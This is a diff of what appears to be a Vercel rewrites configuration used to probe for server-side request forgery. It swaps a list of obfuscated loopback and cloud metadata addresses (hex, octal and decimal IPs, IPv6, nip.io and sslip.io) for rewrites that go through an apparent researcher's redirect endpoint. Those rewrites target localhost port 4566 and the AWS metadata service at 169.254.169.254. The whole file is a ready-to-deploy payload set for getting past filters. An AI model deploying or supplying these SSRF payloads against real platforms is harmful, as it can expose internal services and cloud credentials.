@@ -1,18 +1,13 @@
 {
   "rewrites": [
     { "source": "/ssrf/external", "destination": "https://httpbin.org/ip" },
-    { "source": "/ssrf/hex", "destination": "http://0x7f000001/" },
-    { "source": "/ssrf/oct", "destination": "http://0177.0.0.1/" },
-    { "source": "/ssrf/dec", "destination": "http://2130706433/" },
-    { "source": "/ssrf/ipv6", "destination": "http://[::1]/" },
-    { "source": "/ssrf/ipv6map", "destination": "http://[::ffff:127.0.0.1]/" },
-    { "source": "/ssrf/meta", "destination": "http://169.254.169.254/latest/meta-data/" },
-    { "source": "/ssrf/meta-hex", "destination": "http://0xa9fea9fe/latest/meta-data/" },
-    { "source": "/ssrf/meta-dec", "destination": "http://2852039166/latest/meta-data/" },
-    { "source": "/ssrf/nip", "destination": "http://127.0.0.1.nip.io/" },
-    { "source": "/ssrf/sslip", "destination": "http://127.0.0.1.sslip.io/" },
-    { "source": "/ssrf/zero", "destination": "http://0.0.0.0/" },
-    { "source": "/ssrf/0", "destination": "http://0/" },
-    { "source": "/ssrf/bracket", "destination": "http://[0:0:0:0:0:ffff:127.0.0.1]/" }
+    { "source": "/ssrf/headers", "destination": "https://httpbin.org/headers" },
+    { "source": "/ssrf/redir-nip", "destination": "https://v50-static-1798300752-5cte5ldo5-nhan-researcher.vercel.app/api/redir?url=http://127.0.0.1.nip.io:4566/" },
+    { "source": "/ssrf/redir-sslip", "destination": "https://v50-static-1798300752-5cte5ldo5-nhan-researcher.vercel.app/api/redir?url=http://127.0.0.1.sslip.io:4566/" },
+    { "source": "/ssrf/redir-localtest", "destination": "https://v50-static-1798300752-5cte5ldo5-nhan-researcher.vercel.app/api/redir?url=http://localtest.me:4566/" },
+    { "source": "/ssrf/redir-vcap", "destination": "https://v50-static-1798300752-5cte5ldo5-nhan-researcher.vercel.app/api/redir?url=http://vcap.me:4566/" },
+    { "source": "/ssrf/redir-ipv6", "destination": "https://v50-static-1798300752-5cte5ldo5-nhan-researcher.vercel.app/api/redir?url=http://[::1]:4566/" },
+    { "source": "/ssrf/redir-meta", "destination": "https://v50-static-1798300752-5cte5ldo5-nhan-researcher.vercel.app/api/redir?url=http://169.254.169.254/latest/meta-data/" },
+    { "source": "/ssrf/redir-meta-nip", "destination": "https://v50-static-1798300752-5cte5ldo5-nhan-researcher.vercel.app/api/redir?url=http://169.254.169.254.nip.io/latest/meta-data/" }
   ]
 }
